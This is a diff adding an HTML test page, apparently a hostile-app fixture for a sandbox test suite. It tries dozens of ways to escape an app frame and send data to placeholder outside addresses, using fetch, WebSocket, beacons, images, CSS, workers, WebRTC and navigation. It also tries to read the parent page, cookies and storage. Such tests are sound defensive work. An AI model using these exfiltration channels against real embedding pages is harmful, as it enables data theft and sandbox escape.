@@ -1,0 +1,99 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Hostile app</title>
+<body>
+<div id="probe">probe</div>
+<script>
+// Tries every known way out of the app frame. OUT is an outside address, HOST the address
+// of the page that embeds the shell, STUN an outside UDP port. Each attempt carries its
+// name, so the collector can say which one got through. An attempt that can replace the
+// app document (a navigation, a download, a fragment link) runs alone, as its own variant:
+// run with the others it would stop them from reporting.
+const OUT = '__OUT__', HOST = '__HOST__', STUN = '__STUN__', VARIANT = '__VARIANT__'
+const results = {}
+const note = (name, outcome) => { results[name] = String(outcome).slice(0, 160) }
+const attempt = (name, run) => { try { const r = run(); if (r && r.then) r.then(() => note(name, 'resolved'), e => note(name, 'rejected: ' + (e && e.name))); else if (!(name in results)) note(name, 'no error') } catch (e) { note(name, 'threw: ' + e.name) } }
+// one loopback address per attempt, so that no attempt waits behind another's connections
+let attempts = 0
+const out = name => OUT.replace('127.0.0.1', '127.0.0.' + (2 + (attempts++ % 250))) + '/leak?via=' + name
+const add = (tag, attributes, parent = document.body) => { const e = document.createElement(tag); for (const [k, v] of Object.entries(attributes)) e.setAttribute(k, v); parent.append(e); return e }
+
+if (VARIANT === 'location') { location.href = out('location') }
+else if (VARIANT === 'location-host') { location.href = HOST + '/leak?via=location-host' }
+else if (VARIANT === 'meta-refresh') { add('meta', { 'http-equiv': 'refresh', content: '0;url=' + out('meta-refresh') }, document.head) }
+else if (VARIANT === 'form') { const f = add('form', { action: out('form'), method: 'get' }); f.submit() }
+else if (VARIANT === 'form-post') { const f = add('form', { action: out('form-post'), method: 'post' }); add('input', { name: 'secret', value: 'x' }, f); f.submit() }
+else if (VARIANT === 'anchor') { add('a', { href: out('anchor') }).click() }
+else if (VARIANT === 'top') { attempt('top.location', () => { top.location = out('top') }); attempt('parent.location', () => { parent.location = out('parent') }) }
+else if (VARIANT === 'anchor-blank') { attempt('anchor-blank', () => add('a', { href: out('anchor-blank'), target: '_blank' }).click()) }
+else if (VARIANT === 'anchor-download') { attempt('anchor-download', () => add('a', { href: out('anchor-download'), download: 'x' }).click()) }
+else if (VARIANT === 'popup-via-form') { attempt('popup-via-form', () => { const f = add('form', { action: out('popup-via-form'), target: '_blank' }); f.submit() }) }
+else if (VARIANT === 'history') { attempt('history', () => { history.pushState({}, '', out('history')) }) }
+else if (VARIANT === 'audio-worklet') { attempt('audio-worklet', () => new AudioContext().audioWorklet.addModule(out('audio-worklet'))) }
+else if (VARIANT === 'anchor-ping') { attempt('anchor-ping', () => add('a', { href: '#', ping: out('anchor-ping') }).click()) }
+else if (VARIANT === 'main') {
+  attempt('fetch', () => fetch(out('fetch')))
+  attempt('fetch-no-cors', () => fetch(out('fetch-no-cors'), { mode: 'no-cors' }))
+  attempt('fetch-host', () => fetch(HOST + '/leak?via=fetch-host', { mode: 'no-cors', credentials: 'include' }))
+  attempt('fetch-keepalive', () => fetch(out('fetch-keepalive'), { mode: 'no-cors', keepalive: true, method: 'POST', body: 'x' }))
+  attempt('xhr', () => { const x = new XMLHttpRequest(); x.open('GET', out('xhr')); x.onerror = () => note('xhr', 'error event'); x.onload = () => note('xhr', 'LOADED'); x.send() })
+  attempt('websocket', () => { const w = new WebSocket(OUT.replace('http', 'ws') + '/leak?via=websocket'); w.onopen = () => note('websocket', 'OPENED'); w.onerror = () => note('websocket', 'error event') })
+  attempt('eventsource', () => { const s = new EventSource(out('eventsource')); s.onerror = () => note('eventsource', 'error event'); s.onopen = () => note('eventsource', 'OPENED') })
+  attempt('beacon', () => note('beacon', navigator.sendBeacon(out('beacon'), 'x')))
+  attempt('image', () => { const i = new Image(); i.onload = () => note('image', 'LOADED'); i.onerror = () => note('image', 'error event'); i.src = out('image') })
+  attempt('img-element', () => add('img', { src: out('img-element') }))
+  attempt('img-srcset', () => add('img', { srcset: out('img-srcset') + ' 2x' }))
+  attempt('picture-source', () => { const p = add('picture', {}); add('source', { srcset: out('picture-source') }, p); add('img', {}, p) })
+  attempt('script', () => add('script', { src: out('script') }))
+  attempt('module-script', () => add('script', { type: 'module', src: out('module-script') }))
+  attempt('dynamic-import', () => import(out('dynamic-import')))
+  attempt('stylesheet', () => add('link', { rel: 'stylesheet', href: out('stylesheet') }, document.head))
+  attempt('style-import', () => { add('style', {}, document.head).textContent = `@import url("${out('style-import')}");` })
+  attempt('style-background', () => { add('style', {}, document.head).textContent = `#probe{background:url("${out('style-background')}")}` })
+  attempt('inline-style-background', () => add('div', { style: `width:5px;height:5px;background:url("${out('inline-style-background')}")` }))
+  attempt('font-face', () => { add('style', {}, document.head).textContent = `@font-face{font-family:leak;src:url("${out('font-face')}")} #probe{font-family:leak}` })
+  attempt('font-api', () => new FontFace('leak2', `url(${out('font-api')})`).load())
+  attempt('audio', () => add('audio', { src: out('audio'), autoplay: '' }))
+  attempt('video', () => add('video', { src: out('video'), poster: out('video-poster') }))
+  attempt('track', () => { const v = add('video', {}); add('track', { src: out('track'), default: '' }, v) })
+  attempt('object', () => add('object', { data: out('object') }))
+  attempt('embed', () => add('embed', { src: out('embed') }))
+  attempt('svg-image', () => { add('div', {}).innerHTML = `<svg width="5" height="5"><image href="${out('svg-image')}" width="5" height="5"/></svg>` })
+  attempt('svg-use', () => { add('div', {}).innerHTML = `<svg width="5" height="5"><use href="${out('svg-use')}#x"/></svg>` })
+  for (const rel of ['prefetch', 'preconnect', 'dns-prefetch', 'preload', 'modulepreload', 'prerender', 'icon', 'manifest']) {
+    attempt('link-' + rel, () => add('link', { rel, href: out('link-' + rel), as: 'fetch' }, document.head))
+  }
+  attempt('speculation-prefetch', () => { add('script', { type: 'speculationrules' }).textContent = JSON.stringify({ prefetch: [{ source: 'list', urls: [out('speculation-prefetch')] }], prerender: [{ source: 'list', urls: [out('speculation-prerender')] }] }) })
+  attempt('iframe', () => add('iframe', { src: out('iframe') }))
+  attempt('iframe-srcdoc', () => add('iframe', { srcdoc: `<script>fetch("${out('iframe-srcdoc')}",{mode:"no-cors"})<\/script><img src="${out('iframe-srcdoc-img')}">` }))
+  attempt('iframe-data', () => add('iframe', { src: 'data:text/html,' + encodeURIComponent(`<img src="${out('iframe-data')}">`) }))
+  attempt('iframe-blob', () => add('iframe', { src: URL.createObjectURL(new Blob([`<img src="${out('iframe-blob')}">`], { type: 'text/html' })) }))
+  attempt('window-open', () => note('window-open', window.open(out('window-open')) ? 'OPENED' : 'null'))
+  attempt('worker-blob', () => { const w = new Worker(URL.createObjectURL(new Blob([`fetch("${out('worker-blob')}",{mode:"no-cors"}).then(()=>postMessage("FETCHED"),()=>postMessage("blocked"))`]))); w.onmessage = e => note('worker-blob', e.data); w.onerror = () => note('worker-blob', 'error event') })
+  attempt('worker-data', () => { const w = new Worker('data:text/javascript,' + encodeURIComponent(`fetch("${out('worker-data')}",{mode:"no-cors"}).then(()=>postMessage("FETCHED"),()=>postMessage("blocked"))`)); w.onmessage = e => note('worker-data', e.data); w.onerror = () => note('worker-data', 'error event') })
+  attempt('worker-url', () => { const w = new Worker(out('worker-url')); w.onerror = () => note('worker-url', 'error event') })
+  attempt('shared-worker', () => new SharedWorker(out('shared-worker')))
+  attempt('service-worker', () => navigator.serviceWorker.register(out('service-worker')))
+  attempt('webrtc', () => { const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:' + STUN }] }); pc.createDataChannel('x'); return pc.createOffer().then(o => pc.setLocalDescription(o)) })
+  attempt('webtransport', () => { new WebTransport(OUT.replace('http', 'https') + '/leak?via=webtransport') })
+  attempt('css-paint-worklet', () => CSS.paintWorklet.addModule(out('css-paint-worklet')))
+  attempt('base-href', () => { add('base', { href: OUT + '/' }, document.head); add('img', { src: 'leak?via=base-href' }) })
+  attempt('csp-meta-relax', () => { add('meta', { 'http-equiv': 'Content-Security-Policy', content: "default-src *; connect-src *; img-src *" }, document.head); add('img', { src: out('csp-meta-relax') }) })
+  // reading the shell, the host and anything stored
+  attempt('read-parent-document', () => note('read-parent-document', parent.document ? 'READ' : 'null'))
+  attempt('read-top-document', () => note('read-top-document', top.document ? 'READ' : 'null'))
+  attempt('read-parent-location', () => note('read-parent-location', 'READ ' + parent.location.href))
+  attempt('read-top-location', () => note('read-top-location', 'READ ' + top.location.href))
+  attempt('read-cookie', () => note('read-cookie', 'READ [' + document.cookie + ']'))
+  attempt('write-cookie', () => { document.cookie = 'leak=1'; note('write-cookie', 'no error') })
+  attempt('local-storage', () => { localStorage.setItem('leak', '1'); note('local-storage', 'STORED') })
+  attempt('session-storage', () => { sessionStorage.setItem('leak', '1'); note('session-storage', 'STORED') })
+  attempt('indexed-db', () => new Promise((resolve, reject) => { const r = indexedDB.open('leak'); r.onsuccess = () => { note('indexed-db', 'OPENED'); resolve() }; r.onerror = () => reject(r.error) }))
+  attempt('cache-storage', () => caches.open('leak').then(() => note('cache-storage', 'OPENED')))
+  attempt('parent-frames', () => note('parent-frames', 'length ' + parent.frames.length))
+  attempt('origin', () => note('origin', self.origin))
+  attempt('document-domain', () => { document.domain = '127.0.0.1' })
+  attempt('print', () => { /* would open a dialog: modals need allow-modals */ alert('x'); note('print', 'no error') })
+}
+setTimeout(() => parent.postMessage({ type: 'results', variant: VARIANT, results }, '*'), 2500)
+</script>
